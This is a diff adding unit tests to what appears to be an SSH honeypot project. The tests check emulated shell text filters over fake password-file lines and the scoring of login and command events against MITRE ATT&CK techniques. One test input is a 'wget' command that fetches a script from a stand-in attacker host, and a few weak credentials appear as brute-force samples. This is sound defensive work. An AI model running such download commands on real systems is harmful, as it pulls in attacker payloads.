@@ -19,7 +19,13 @@ from cowriex.commands import CommandAdapter
 from cowriex.commands.base import commands as cmd_registry
 from cowriex.config import LLMSettings, load_settings
 from cowriex.hassh import HASSHDNA, hassh_action_applies, infer_client_software, is_synthetic_hassh
-from cowriex.mitre import _normalize_homoglyphs, score_command
+from cowriex.mitre import (
+    _normalize_homoglyphs,
+    get_technique_info,
+    score_auth_event,
+    score_command,
+    score_event,
+)
 from cowriex.sandbox import DockerSandbox, DockerSDKSandbox, FirecrackerSandbox, GVisorSandbox, create_sandbox
 from cowriex.sensor.fingerprint import extract_hassh
 from cowriex.sensor.limits import ConnectionLimiter
@@ -388,6 +394,78 @@ def test_fingerprint_extract_hassh_paths() -> None:
     )
     assert hassh4 and algos4 and algos4.startswith("client:SSH-2.0-OpenSSH_9.6;server:")
     assert is_synthetic_hassh(hassh4, algos4)
+
+
+def test_pipe_filter_commands_with_stdin() -> None:
+    vfs = VirtualFileSystem.for_deception("full", seed_canary_keys=True)
+    adapter = CommandAdapter(fs=vfs, hostname="prod-node-01", username="root")
+    adapter.stdin = (
+        "root:x:0:0:root:/root:/bin/bash\n"
+        "admin:x:1000:1000::/home/admin:/bin/bash\n"
+        "nobody:x:65534:65534::/nonexistent:/usr/sbin/nologin\n"
+    )
+    assert adapter.run("grep root") == "root:x:0:0:root:/root:/bin/bash\n"
+    assert "root" in adapter.run("grep -i ROOT")
+    assert "nobody" not in adapter.run("grep -v nobody")
+    assert adapter.run("grep -c root") == "1\n"
+    assert adapter.run("grep -n root").startswith("1:root:")
+    assert adapter.run("grep -F root").startswith("root:")
+    assert adapter.run("grep nomatch") == ""
+
+    assert adapter.run("cut -d: -f1") == "root\nadmin\nnobody\n"
+    assert adapter.run("cut -d: -f1,3") == "root:0\nadmin:1000\nnobody:65534\n"
+    assert adapter.run("cut -d: -f1-2").startswith("root:x\nadmin:x\n")
+    assert adapter.run("cut -f1").startswith("root:x:0:0")
+    assert adapter.run("cut -d: -f a,b") == ""
+
+    assert adapter.run("tr a-z A-Z").startswith("ROOT:X:0:0:ROOT")
+    assert ":" not in adapter.run("tr -d :")
+    assert adapter.run("tr -s x") != ""
+
+    assert adapter.run("sed 's/root/toor/g'").startswith("toor:x:0:0:toor")
+    assert adapter.run("sed -n '1p'") == ""
+    assert adapter.run("sed 's/ROOT/BOSS/i'").startswith("BOSS:x:0:0:root")
+
+    assert adapter.run("sort").startswith("admin:")
+    assert adapter.run("sort -r").startswith("root:")
+    assert adapter.run("sort -n") != ""
+    assert adapter.run("sort -u").startswith("admin:")
+
+    assert adapter.run("uniq").startswith("root:")
+    assert adapter.run("uniq -c").startswith("1 root:")
+    assert adapter.run("uniq -d") == ""
+    assert adapter.run("uniq -u").startswith("root:")
+
+    assert adapter.run("awk -F: '{print $1}'") == "root\nadmin\nnobody\n"
+    assert adapter.run("awk -F: '{print $1, $3}'") == "root 0\nadmin 1000\nnobody 65534\n"
+    assert adapter.run("awk '{print $1}'").startswith("root:x:0:0")
+    assert adapter.run("awk -F: '{print $99}'") == "\n\n\n"
+
+
+def test_mitre_auth_and_event_scorers() -> None:
+    assert get_technique_info("T1105")["name"] == "Ingress Tool Transfer"
+    assert get_technique_info("NOPE") == {}
+
+    scored = score_auth_event("root", 6, "password")
+    assert "T1110" in scored["mitre_techniques"] and "T1078" in scored["mitre_techniques"]
+    assert scored["risk_score"] == 43
+    assert score_auth_event("unknownuser", 1, "strongpass")["risk_score"] == 0
+    weak = score_auth_event("unknownuser", 2, "123456")
+    assert weak["mitre_techniques"] == ["T1110"]
+    assert weak["risk_score"] == 10
+    admin = score_auth_event("admin", 1, "x")
+    assert admin["mitre_techniques"] == ["T1078"]
+    assert admin["risk_score"] == 15
+
+    login = score_event("cowriex.login.failed", {"username": "root", "attempt": "5", "password": "toor"})
+    assert "T1110" in login["mitre_techniques"]
+    bad_attempt = score_event("cowriex.login.failed", {"username": "guest", "attempt": "abc"})
+    assert bad_attempt["mitre_techniques"] == ["T1078"]
+    assert "T1105" in score_event("cowriex.command.input", {"input": "wget http://evil.test/a.sh"})["mitre_techniques"]
+    assert "T1033" in score_event("cowriex.command.exec", {"input": "id"})["mitre_techniques"]
+    token = score_event("cowriex.honeytoken.access", {})
+    assert token["risk_score"] == 85 and token["mitre_techniques"] == ["T1555"]
+    assert score_event("cowriex.other", {})["risk_score"] == 0
 
 
 def test_hassh_dna_database_shape_and_eviction() -> None:
